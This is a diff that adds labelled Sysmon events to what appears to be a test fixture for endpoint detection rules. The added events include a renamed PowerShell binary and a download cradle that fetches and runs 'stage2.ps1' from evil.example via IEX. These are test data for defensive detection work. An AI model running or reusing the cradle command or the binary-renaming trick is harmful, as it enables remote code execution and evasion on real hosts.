@@ -210,5 +210,83 @@
       "ParentImage": "C:\\Windows\\System32\\cmd.exe", "ParentCommandLine": "cmd.exe",
       "User": "TESTHOST\\<user>"
     }
+  },
+  {
+    "label": "malicious",
+    "case": "powershell.exe copied to a user-writable folder under a harmless name; Sysmon's OriginalFileName still says PowerShell.EXE",
+    "expected_rule": "RENAMED_SYSTEM_BINARY",
+    "raw": {
+      "EventID": 1,
+      "TimeCreated": "2026-08-20T10:18:00+00:00",
+      "Computer": "TESTHOST",
+      "ProcessGuid": "p17",
+      "ProcessId": 1017,
+      "Image": "C:\\Users\\Public\\Libraries\\svchost-update.exe",
+      "CommandLine": "svchost-update.exe -File C:\\Users\\Public\\Libraries\\sync.ps1",
+      "OriginalFileName": "PowerShell.EXE",
+      "ParentProcessGuid": "pp8",
+      "ParentProcessId": 980,
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+      "User": "TESTHOST\\<user>"
+    }
+  },
+  {
+    "label": "benign",
+    "case": "PowerShell 7 under its normal name; its OriginalFileName is pwsh.dll, which must not count as a rename",
+    "raw": {
+      "EventID": 1,
+      "TimeCreated": "2026-08-20T10:19:00+00:00",
+      "Computer": "TESTHOST",
+      "ProcessGuid": "p18",
+      "ProcessId": 1018,
+      "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+      "CommandLine": "pwsh.exe -File C:\\Scripts\\update-inventory.ps1",
+      "OriginalFileName": "pwsh.dll",
+      "ParentProcessGuid": "pp8",
+      "ParentProcessId": 980,
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+      "User": "TESTHOST\\<user>"
+    }
+  },
+  {
+    "label": "malicious",
+    "case": "PowerShell download cradle: fetches a script and runs it in memory with IEX, no suspicious flags",
+    "expected_rule": "POWERSHELL_DOWNLOAD_CRADLE",
+    "raw": {
+      "EventID": 1,
+      "TimeCreated": "2026-08-20T10:20:00+00:00",
+      "Computer": "TESTHOST",
+      "ProcessGuid": "p19",
+      "ProcessId": 1019,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -Command \"IEX (New-Object Net.WebClient).DownloadString('http://evil.example/stage2.ps1')\"",
+      "OriginalFileName": "PowerShell.EXE",
+      "ParentProcessGuid": "pp7",
+      "ParentProcessId": 970,
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "cmd.exe",
+      "User": "TESTHOST\\<user>"
+    }
+  },
+  {
+    "label": "benign",
+    "case": "PowerShell downloads a file to disk but doesn't execute it",
+    "raw": {
+      "EventID": 1,
+      "TimeCreated": "2026-08-20T10:21:00+00:00",
+      "Computer": "TESTHOST",
+      "ProcessGuid": "p20",
+      "ProcessId": 1020,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -Command \"Invoke-WebRequest https://example.com/report.csv -OutFile C:\\Reports\\report.csv\"",
+      "OriginalFileName": "PowerShell.EXE",
+      "ParentProcessGuid": "pp7",
+      "ParentProcessId": 970,
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "cmd.exe",
+      "User": "TESTHOST\\<user>"
+    }
   }
 ]
